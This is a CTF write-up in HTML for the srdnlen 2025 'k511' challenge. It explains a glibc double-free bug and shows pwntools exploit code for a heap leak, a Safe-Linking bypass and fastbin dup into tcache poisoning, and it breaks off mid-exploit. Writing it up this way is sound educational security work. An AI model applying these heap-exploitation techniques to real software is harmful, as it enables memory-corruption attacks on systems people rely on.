@@ -1,0 +1,371 @@
+<!DOCTYPE html>
+<html lang="en-us"><head>
+  <meta charset="utf-8" />
+  <meta http-equiv="X-UA-Compatible" content="IE=edge" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+   <meta name="description" content="Writeup on k511 challenge from srdnlen CTF 2025.
+
+Preambule
+This writeup will not deep dive into malloc internals. If you&rsquo;re not familiar with those, I strongly recommend reading
+resources as
+Understanding the GLIBC Heap Implementation Part 1 and
+Part 2 first.
+It is a heap-based exploit, leveraging a double-free vulnerability into fastbin dup and tcache poisoning.
+I discovered while solving this challenge a way to achieve tcache poisoning without a use-after-free primitive,
+thanks to a fastbin optimization feature.">  
+
+  <title>
+    
+      srdnlen CTF 2025 - k511 writeup
+    
+  </title>
+
+
+  <link rel="shortcut icon" type="image/x-icon" href="/" />
+  
+  
+  
+  <link rel="stylesheet" href="/css/main.51652302d3a998bf7887aed5c2cf89141bbebdf45a2c8f87b0717a3cf4f51c4e53c694c328fb1de78c3a625a1c01f80745bf1f2f42c040647a245cbbb6c2d1d7.css" integrity="sha512-UWUjAtOpmL94h67Vws&#43;JFBu&#43;vfRaLI&#43;HsHF6PPT1HE5TxpTDKPsd54w6YlocAfgHRb8fL0LAQGR6JFy7tsLR1w==" />
+  
+</head>
+<body a="auto">
+        <main class="page-content" aria-label="Content">
+            <div class="w">
+                <div class="post-meta">
+                    <a href="/">..</a>
+
+                    <p>
+                        <time datetime="2025-01-19 13:29:57 &#43;0100 CET">
+                            2025-01-19
+                        </time>
+                    </p>
+                </div>
+
+<article>
+    <h1>srdnlen CTF 2025 - k511 writeup</h1>
+
+    
+
+    <p>Writeup on k511 challenge from srdnlen CTF 2025.</p>
+<hr>
+<h2 id="preambule">Preambule</h2>
+<p>This writeup will not deep dive into malloc internals. If you&rsquo;re not familiar with those, I strongly recommend reading
+resources as
+<a href="https://azeria-labs.com/heap-exploitation-part-1-understanding-the-glibc-heap-implementation/"><em>Understanding the GLIBC Heap Implementation Part 1</em></a> and
+<a href="https://azeria-labs.com/heap-exploitation-part-2-glibc-heap-free-bins/"><em>Part 2</em></a> first.</p>
+<p>It is a heap-based exploit, leveraging a <em>double-free</em> vulnerability into <em>fastbin dup</em> and <em>tcache poisoning</em>.
+I discovered while solving this challenge a way to achieve tcache poisoning without a <em>use-after-free</em> primitive,
+thanks to a fastbin optimization feature.</p>
+<p>Libc binary isn&rsquo;t provided thus its version isn&rsquo;t known.</p>
+<h2 id="binary-analysis">Binary analysis</h2>
+<p>Ghidra generated pseudo code</p>
+<h3 id="finding-a-primitive">Finding a primitive</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#66d9ef">int</span> <span style="color:#a6e22e">main</span>(<span style="color:#66d9ef">void</span>)
+</span></span><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  ...
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">setbuf</span>(stdout,(<span style="color:#66d9ef">char</span> <span style="color:#f92672">*</span>)<span style="color:#ae81ff">0x0</span>);
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">setbuf</span>(stdin,(<span style="color:#66d9ef">char</span> <span style="color:#f92672">*</span>)<span style="color:#ae81ff">0x0</span>);
+</span></span><span style="display:flex;"><span>  storage <span style="color:#f92672">=</span> <span style="color:#a6e22e">calloc</span>(<span style="color:#ae81ff">0x10</span>,<span style="color:#ae81ff">8</span>);
+</span></span><span style="display:flex;"><span>  ...
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">implant_core_memory</span>(storage);
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">while</span>( true ) {
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">while</span>( true ) {
+</span></span><span style="display:flex;"><span>      <span style="color:#66d9ef">while</span>( true ) {
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">while</span>( true ) {
+</span></span><span style="display:flex;"><span>          <span style="color:#a6e22e">puts</span>(<span style="color:#e6db74">&#34;1) Create new memory</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>                <span style="color:#e6db74">&#34;2) Recollect memory</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>                <span style="color:#e6db74">&#34;3) Erase memory</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#34;</span>
+</span></span><span style="display:flex;"><span>                <span style="color:#e6db74">&#34;4) Quit.</span><span style="color:#ae81ff">\n</span><span style="color:#e6db74">&#34;</span>);
+</span></span><span style="display:flex;"><span>                
+</span></span><span style="display:flex;"><span>          <span style="color:#a6e22e">__isoc99_scanf</span>(<span style="color:#f92672">&amp;</span>fmt_int, <span style="color:#f92672">&amp;</span>choice);
+</span></span><span style="display:flex;"><span>          <span style="color:#a6e22e">getchar</span>();
+</span></span><span style="display:flex;"><span>          <span style="color:#66d9ef">if</span> (choice <span style="color:#f92672">!=</span> <span style="color:#ae81ff">1</span>) <span style="color:#66d9ef">break</span>;
+</span></span><span style="display:flex;"><span>          <span style="color:#a6e22e">implant_user_memory</span>(storage);
+</span></span><span style="display:flex;"><span>        }
+</span></span><span style="display:flex;"><span>        <span style="color:#66d9ef">if</span> (choice <span style="color:#f92672">!=</span> <span style="color:#ae81ff">2</span>) <span style="color:#66d9ef">break</span>;
+</span></span><span style="display:flex;"><span>        index <span style="color:#f92672">=</span> <span style="color:#a6e22e">collect_num</span>(<span style="color:#ae81ff">1</span>, <span style="color:#ae81ff">0x10</span>);
+</span></span><span style="display:flex;"><span>        <span style="color:#a6e22e">recall_memory</span>(storage, index);
+</span></span><span style="display:flex;"><span>      }
+</span></span><span style="display:flex;"><span>      <span style="color:#66d9ef">if</span> (choice <span style="color:#f92672">!=</span> <span style="color:#ae81ff">3</span>) <span style="color:#66d9ef">break</span>;
+</span></span><span style="display:flex;"><span>      index <span style="color:#f92672">=</span> <span style="color:#a6e22e">collect_num</span>(<span style="color:#ae81ff">1</span>, <span style="color:#ae81ff">0x10</span>);
+</span></span><span style="display:flex;"><span>      <span style="color:#a6e22e">erase_memory</span>(storage, index);
+</span></span><span style="display:flex;"><span>    }
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> (choice <span style="color:#f92672">==</span> <span style="color:#ae81ff">4</span>) <span style="color:#66d9ef">break</span>;
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">puts</span>(<span style="color:#e6db74">&#34;Sorry, try again.&#34;</span>);
+</span></span><span style="display:flex;"><span>  }
+</span></span><span style="display:flex;"><span>  ...
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p><code>k511.elf</code> exposes 3 features on a 16 * 8 bytes <code>calloc</code>&lsquo;ed memory area:</p>
+<ul>
+<li><code>implant_user_memory</code>: allocate a chunk and store it in the first available (=empty) slot</li>
+<li><code>recall_memory</code>: show chunk content at desired index if no empty slot between storage&rsquo;s start and chunk at index</li>
+<li><code>erase_memory</code>: <code>free()</code> chunk at desired index, but without systematically null out the freed pointer:</li>
+</ul>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">erase_memory</span>(<span style="color:#66d9ef">long</span> storage, uint at)
+</span></span><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  uint index;
+</span></span><span style="display:flex;"><span>  
+</span></span><span style="display:flex;"><span>  
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">free</span>(storage <span style="color:#f92672">+</span> at <span style="color:#f92672">*</span> <span style="color:#ae81ff">8</span>);                           <span style="color:#75715e">// [1]
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>  index <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>;
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">while</span>( true ) {
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> (at <span style="color:#f92672">&lt;</span> index) {
+</span></span><span style="display:flex;"><span>      <span style="color:#a6e22e">puts</span>(<span style="color:#e6db74">&#34;Ran out of memory.&#34;</span>);
+</span></span><span style="display:flex;"><span>      <span style="color:#66d9ef">return</span>;
+</span></span><span style="display:flex;"><span>    }
+</span></span><span style="display:flex;"><span>    <span style="color:#66d9ef">if</span> (<span style="color:#f92672">*</span>(<span style="color:#66d9ef">long</span> <span style="color:#f92672">*</span>)(storage <span style="color:#f92672">+</span> index <span style="color:#f92672">*</span> <span style="color:#ae81ff">8</span>) <span style="color:#f92672">==</span> <span style="color:#ae81ff">0</span>) <span style="color:#66d9ef">break</span>; <span style="color:#75715e">// [2]
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    <span style="color:#66d9ef">if</span> (at <span style="color:#f92672">==</span> index) {                              <span style="color:#75715e">// [3]
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>      <span style="color:#f92672">*</span>(<span style="color:#66d9ef">long</span> <span style="color:#f92672">*</span>)(storage <span style="color:#f92672">+</span> index <span style="color:#f92672">*</span> <span style="color:#ae81ff">8</span>) <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>;           <span style="color:#75715e">// [4]
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>      <span style="color:#a6e22e">printf</span>(<span style="color:#e6db74">&#34;Erased at slot %d&#34;</span>,(ulong)index);
+</span></span><span style="display:flex;"><span>      <span style="color:#66d9ef">return</span>;
+</span></span><span style="display:flex;"><span>    }
+</span></span><span style="display:flex;"><span>    index <span style="color:#f92672">=</span> index <span style="color:#f92672">+</span> <span style="color:#ae81ff">1</span>;
+</span></span><span style="display:flex;"><span>  }
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">puts</span>(<span style="color:#e6db74">&#34;There</span><span style="color:#ae81ff">\&#39;</span><span style="color:#e6db74">s a hole in your memory somewhere...&#34;</span>);
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">return</span>;
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><p><code>[1]</code> Pointer at offset will always be passed to <code>free()</code> without check
+but <code>[2]</code> if an empty slot is encountered before the slot we just freed
+<code>[3]</code> program will never reach this condition
+and <code>[4]</code> therefore will never null out the pointer.</p>
+<p>Here is the <strong><em>double-free primitive</em></strong> we&rsquo;ll leverage to exploit this binary.</p>
+<h3 id="target">Target</h3>
+<p>First slot of <code>storage</code> is init in <code>implant_core_memory()</code> and contains the flag:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c" data-lang="c"><span style="display:flex;"><span>  buffer <span style="color:#f92672">=</span> <span style="color:#a6e22e">malloc</span>(<span style="color:#ae81ff">0x40</span>);
+</span></span><span style="display:flex;"><span>  flag <span style="color:#f92672">=</span> <span style="color:#a6e22e">getenv</span>(<span style="color:#e6db74">&#34;FLAG&#34;</span>);
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">snprintf</span>(buffer, <span style="color:#ae81ff">0x40</span>, <span style="color:#e6db74">&#34;%s&#34;</span>, flag);
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">add_mem_to_record</span>(storage, buffer);
+</span></span></code></pre></div><p>Then our goal isn&rsquo;t to get a remote code execution, but to find a way to leak the content of this first chunk.</p>
+<p>So why couldn&rsquo;t we call <code>recall_memory()</code> on slot at offset <code>0</code> ? Because <code>collect_num()</code> forces index to be contained
+in <em>[1, 15]</em> range:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#66d9ef">int</span> <span style="color:#a6e22e">collect_num</span>(<span style="color:#66d9ef">char</span> check_num, <span style="color:#66d9ef">int</span> max)
+</span></span><span style="display:flex;"><span>{
+</span></span><span style="display:flex;"><span>  <span style="color:#75715e">// ...
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>  <span style="color:#a6e22e">scanf</span>(<span style="color:#f92672">&amp;</span>fmt_int, <span style="color:#f92672">&amp;</span>index);
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">getchar</span>();
+</span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">if</span> (check_num <span style="color:#f92672">!=</span> <span style="color:#ae81ff">0</span> <span style="color:#f92672">&amp;&amp;</span> (index <span style="color:#f92672">==</span> <span style="color:#ae81ff">0</span> <span style="color:#f92672">||</span> max <span style="color:#f92672">&lt;=</span> index)) {
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">puts</span>(<span style="color:#e6db74">&#34;You cannot select that.&#34;</span>);
+</span></span><span style="display:flex;"><span>    <span style="color:#a6e22e">exit</span>(<span style="color:#ae81ff">0</span>);
+</span></span><span style="display:flex;"><span>  }
+</span></span><span style="display:flex;"><span>  <span style="color:#75715e">// ...
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>  <span style="color:#66d9ef">return</span> index;
+</span></span><span style="display:flex;"><span>}
+</span></span></code></pre></div><h2 id="exploitation">Exploitation</h2>
+<p>Thanks to the <em>double-free</em> vulnerability, we are going to build an exploit chain to allocate a chunk over <code>storage</code>,
+write flag&rsquo;s chunk address to a slot at offset &gt; 0 then read it with <code>recall_memory()</code>.</p>
+<h3 id="setup">Setup</h3>
+<p>Challenge is hosted on a remote server, stdin/stdout/stderr piped to a TCP socket.</p>
+<p>Here is first lines of the exploit script with implemented functions to communicate with the program:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">from</span> pwn <span style="color:#f92672">import</span> <span style="color:#f92672">*</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>context<span style="color:#f92672">.</span>terminal <span style="color:#f92672">=</span> [<span style="color:#e6db74">&#34;tmux&#34;</span>, <span style="color:#e6db74">&#34;splitw&#34;</span>, <span style="color:#e6db74">&#34;-h&#34;</span>]
+</span></span><span style="display:flex;"><span>elf <span style="color:#f92672">=</span> context<span style="color:#f92672">.</span>binary <span style="color:#f92672">=</span> ELF(<span style="color:#e6db74">&#34;./k511.elf&#34;</span>, checksec<span style="color:#f92672">=</span><span style="color:#66d9ef">False</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>CHALL_ENV <span style="color:#f92672">=</span> {<span style="color:#e6db74">&#39;FLAG&#39;</span>: <span style="color:#e6db74">&#39;Z&#39;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">32</span>}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">start</span>():
+</span></span><span style="display:flex;"><span>	gs <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;&#39;&#39;
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    continue
+</span></span></span><span style="display:flex;"><span><span style="color:#e6db74">    &#39;&#39;&#39;</span>
+</span></span><span style="display:flex;"><span>	<span style="color:#66d9ef">if</span> args<span style="color:#f92672">.</span>GDB:
+</span></span><span style="display:flex;"><span>		<span style="color:#66d9ef">return</span> gdb<span style="color:#f92672">.</span>debug(elf<span style="color:#f92672">.</span>path, gdbscript<span style="color:#f92672">=</span>gs, env<span style="color:#f92672">=</span>CHALL_ENV)
+</span></span><span style="display:flex;"><span>	<span style="color:#66d9ef">if</span> args<span style="color:#f92672">.</span>REMOTE:
+</span></span><span style="display:flex;"><span>		<span style="color:#66d9ef">return</span> remote(<span style="color:#e6db74">&#39;k511.challs.srdnlen.it&#39;</span>, <span style="color:#ae81ff">1660</span>)
+</span></span><span style="display:flex;"><span>	<span style="color:#66d9ef">return</span> process(elf<span style="color:#f92672">.</span>path, env<span style="color:#f92672">=</span>CHALL_ENV)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">alloc</span>(buffer):
+</span></span><span style="display:flex;"><span>	io<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;1&#39;</span>)
+</span></span><span style="display:flex;"><span>	io<span style="color:#f92672">.</span>sendlineafter(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;Input your memory (max 64 chars).&#39;</span>, buffer)
+</span></span><span style="display:flex;"><span>	io<span style="color:#f92672">.</span>recvuntil(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;Memorized in slot &#39;</span>)
+</span></span><span style="display:flex;"><span>	<span style="color:#66d9ef">return</span> int(io<span style="color:#f92672">.</span>recvuntil(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;.&#39;</span>, drop<span style="color:#f92672">=</span><span style="color:#66d9ef">True</span>))
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">show</span>(at):
+</span></span><span style="display:flex;"><span>	io<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;2&#39;</span>)
+</span></span><span style="display:flex;"><span>	io<span style="color:#f92672">.</span>sendlineafter(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;Select the number you require.&#39;</span>, bytes(str(at), <span style="color:#e6db74">&#39;ascii&#39;</span>))
+</span></span><span style="display:flex;"><span>	io<span style="color:#f92672">.</span>recvuntil(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;&#34;&#39;</span>)
+</span></span><span style="display:flex;"><span>	<span style="color:#66d9ef">return</span> io<span style="color:#f92672">.</span>recvuntil(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;&#34;&#39;</span>, drop<span style="color:#f92672">=</span><span style="color:#66d9ef">True</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">free</span>(at):
+</span></span><span style="display:flex;"><span>	io<span style="color:#f92672">.</span>sendline(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;3&#39;</span>)
+</span></span><span style="display:flex;"><span>	io<span style="color:#f92672">.</span>sendlineafter(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;Select the number you require.&#39;</span>, bytes(str(at), <span style="color:#e6db74">&#39;ascii&#39;</span>))
+</span></span></code></pre></div><h3 id="heap-leak">Heap leak</h3>
+<p>To leak a heap address, we are going to exploit the vulnerability in <code>erase_memory()</code>.
+If a chunk located after an empty slot is freed, its pointer isn&rsquo;t set to <code>null</code> in <code>storage</code>:</p>
+<p><img src="/images/schema_dark.svg" alt="Scenario 1: Across columns"></p>
+<p>We succeed to keep a freed pointer in <code>storage</code> (<em>chunk 2</em>), but we can&rsquo;t read it yet as there is now an empty
+slot just before the freed slot.</p>
+<p>Next allocation will fill the empty slot with the previously freed chunk.
+Freeing 3rd slot will allow us to read the freed chunk metadata in slot 2.</p>
+<p><img src="/images/schema2_dark.svg" alt="Scenario 1: Across columns"></p>
+<p>Calling <code>recall_memory()</code> on 2nd slot will leak the mangled <code>fd</code> pointer of the first 0x30&rsquo;s tcache bin.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>io <span style="color:#f92672">=</span> start()
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">for</span> i <span style="color:#f92672">in</span> range(<span style="color:#ae81ff">4</span>):
+</span></span><span style="display:flex;"><span>	alloc(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;A&#39;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">32</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>free(<span style="color:#ae81ff">1</span>)          <span style="color:#75715e"># create empty slot</span>
+</span></span><span style="display:flex;"><span>free(<span style="color:#ae81ff">2</span>)          <span style="color:#75715e"># free without removing ptr from `storage`</span>
+</span></span><span style="display:flex;"><span>alloc(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;B&#39;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">32</span>) <span style="color:#75715e"># allocate new chunk, ends up in 1st slot </span>
+</span></span><span style="display:flex;"><span>                 <span style="color:#75715e"># slot 1 and 2 now share the same ptr </span>
+</span></span><span style="display:flex;"><span>alloc(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;C&#39;</span> <span style="color:#f92672">*</span> <span style="color:#ae81ff">32</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>free(<span style="color:#ae81ff">2</span>)          <span style="color:#75715e"># free 2nd slot</span>
+</span></span><span style="display:flex;"><span>                 <span style="color:#75715e"># 1st slot contains a freed ptr</span>
+</span></span><span style="display:flex;"><span>mangled_ptr <span style="color:#f92672">=</span> u64(show(<span style="color:#ae81ff">1</span>)<span style="color:#f92672">.</span>ljust(<span style="color:#ae81ff">8</span>, <span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;</span><span style="color:#ae81ff">\x00</span><span style="color:#e6db74">&#39;</span>))
+</span></span><span style="display:flex;"><span>log<span style="color:#f92672">.</span>info(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#39;Leaked mangled pointer: </span><span style="color:#e6db74">{</span>hex(mangled_ptr)<span style="color:#e6db74">}</span><span style="color:#e6db74">&#39;</span>)
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>heap_base <span style="color:#f92672">=</span> mangled_ptr <span style="color:#f92672">&lt;&lt;</span> <span style="color:#ae81ff">12</span>
+</span></span><span style="display:flex;"><span>log<span style="color:#f92672">.</span>success(<span style="color:#e6db74">f</span><span style="color:#e6db74">&#39;Heap base: </span><span style="color:#e6db74">{</span>hex(heap_base)<span style="color:#e6db74">}</span><span style="color:#e6db74">&#39;</span>)
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#f92672">(</span>venv<span style="color:#f92672">)</span> ➜  k511 python exploit.py REMOTE
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> Opening connection to k511.challs.srdnlen.it on port 1660: Done
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> Leaked mangled pointer: 0x563a72ded
+</span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>+<span style="color:#f92672">]</span> Heap base: 0x563a72ded000
+</span></span></code></pre></div><blockquote>
+<p><em>Safe-Linking</em> mitigation has been introduced with glibc 2.32.
+Pointers in fast and tcache bins are now encrypted (=mangled), which prevents
+exploitation without heap leak. Read more on <em>Safe-Linking</em> bypass
+<a href="https://github.com/shellphish/how2heap/blob/master/glibc_2.32/decrypt_safe_linking.c">here</a>.</p>
+</blockquote>
+<h3 id="fastbin-dup-to-tcache-poisoning">Fastbin dup to tcache poisoning</h3>
+<p>Now we successfully leaked heap base address, we are able to bypass <em>Safe-Linking</em>.</p>
+<p>The strategy from now on is to insert a fake chunk into a free bin.
+To do so we need to overwrite <code>fd</code> pointer of a free chunk. As the program doesn&rsquo;t
+allow us to edit chunks, we can achieve a free chunk pointer override by upgrading the
+<strong><em>double-free</em></strong> vulnerability into a <strong><em>use-after-free</em></strong>.</p>
+<p><strong><em>Double-free</em></strong> is impossible on tcache since <em>2.29</em> as it compares the chunk being freed
+to every chunks present in the bin:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#75715e"># malloc/malloc.c#L4209
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> (<span style="color:#a6e22e">__glibc_unlikely</span> (e<span style="color:#f92672">-&gt;</span>key <span style="color:#f92672">==</span> tcache))
+</span></span><span style="display:flex;"><span>  {
+</span></span><span style="display:flex;"><span>    tcache_entry <span style="color:#f92672">*</span>tmp;
+</span></span><span style="display:flex;"><span>    <span style="color:#75715e">// ...
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>    <span style="color:#66d9ef">for</span> (tmp <span style="color:#f92672">=</span> tcache<span style="color:#f92672">-&gt;</span>entries[tc_idx];
+</span></span><span style="display:flex;"><span>	     tmp;
+</span></span><span style="display:flex;"><span>	     tmp <span style="color:#f92672">=</span> <span style="color:#a6e22e">REVEAL_PTR</span> (tmp<span style="color:#f92672">-&gt;</span>next))
+</span></span><span style="display:flex;"><span>      {
+</span></span><span style="display:flex;"><span>        <span style="color:#75715e">// ...
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>        <span style="color:#66d9ef">if</span> (tmp <span style="color:#f92672">==</span> e)
+</span></span><span style="display:flex;"><span>	      <span style="color:#a6e22e">malloc_printerr</span> (<span style="color:#e6db74">&#34;free(): double free detected in tcache 2&#34;</span>);
+</span></span><span style="display:flex;"><span>        <span style="color:#75715e">// ...
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>      }
+</span></span><span style="display:flex;"><span>  }
+</span></span></code></pre></div><p><em><a href="https://elixir.bootlin.com/glibc/glibc-2.32.9000/source/malloc/malloc.c#L4209">source code</a></em></p>
+<p>If the chunk is found in the bin, <code>free()</code> aborts.</p>
+<p>This is not the case on fastbins, where the only double free check is rudimentary, as it checks
+if the chunk being free is the same as the top fastbin chunk:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-c" data-lang="c"><span style="display:flex;"><span><span style="color:#75715e"># malloc/malloc.c#L4288
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span>
+</span></span><span style="display:flex;"><span>fb <span style="color:#f92672">=</span> <span style="color:#f92672">&amp;</span><span style="color:#a6e22e">fastbin</span> (av, idx);
+</span></span><span style="display:flex;"><span><span style="color:#75715e">/* Atomically link P to its fastbin: P-&gt;FD = *FB; *FB = P;  */</span>
+</span></span><span style="display:flex;"><span>mchunkptr old <span style="color:#f92672">=</span> <span style="color:#f92672">*</span>fb;
+</span></span><span style="display:flex;"><span><span style="color:#75715e">// ...
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e"></span><span style="color:#75715e">/* Check that the top of the bin is not the record we are going to
+</span></span></span><span style="display:flex;"><span><span style="color:#75715e">   add (i.e., double free).  */</span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">if</span> (<span style="color:#a6e22e">__builtin_expect</span> (old <span style="color:#f92672">==</span> p, <span style="color:#ae81ff">0</span>))
+</span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">malloc_printerr</span> (<span style="color:#e6db74">&#34;double free or corruption (fasttop)&#34;</span>);
+</span></span></code></pre></div><p><em><a href="https://elixir.bootlin.com/glibc/glibc-2.32.9000/source/malloc/malloc.c#L4288">source code</a></em></p>
+<p>By allocating 2 chunks, and freeing the 1st one, the 2nd and then the 1st one again will put
+the first chunk twice in the fastbin:
+<img src="/images/schema3_dark.svg" alt="Scenario 1: Across columns"></p>
+<p>When allocating <em>A chunk</em>, we can modify <code>fd</code> pointer of the free chunk pointed by <em>chunk B</em>, as
+chunk A is both allocated and in the fastbin.</p>
+<p>Read more about fastbin dup <a href="https://github.com/shellphish/how2heap/blob/master/glibc_2.32/fastbin_dup.c">here</a>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># needed fo fastbin dup</span>
+</span></span><span style="display:flex;"><span>a <span style="color:#f92672">=</span> alloc(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;A&#39;</span> <span style="color:#f92672">*</span> (<span style="color:#ae81ff">0x20</span> <span style="color:#f92672">-</span> <span style="color:#ae81ff">9</span>))
+</span></span><span style="display:flex;"><span>b <span style="color:#f92672">=</span> alloc(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;B&#39;</span> <span style="color:#f92672">*</span> (<span style="color:#ae81ff">0x20</span> <span style="color:#f92672">-</span> <span style="color:#ae81ff">9</span>))
+</span></span><span style="display:flex;"><span>c <span style="color:#f92672">=</span> alloc(<span style="color:#e6db74">b</span><span style="color:#e6db74">&#39;C&#39;</span> <span style="color:#f92672">*</span> (<span style="color:#ae81ff">0x20</span> <span style="color:#f92672">-</span> <span style="color:#ae81ff">9</span>))
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># fill tcache so `a`, `b` and `c` ends up in fastbin</span>
+</span></span><span style="display:flex;"><span><span style="color:#75715e"># instead of tcache</span>
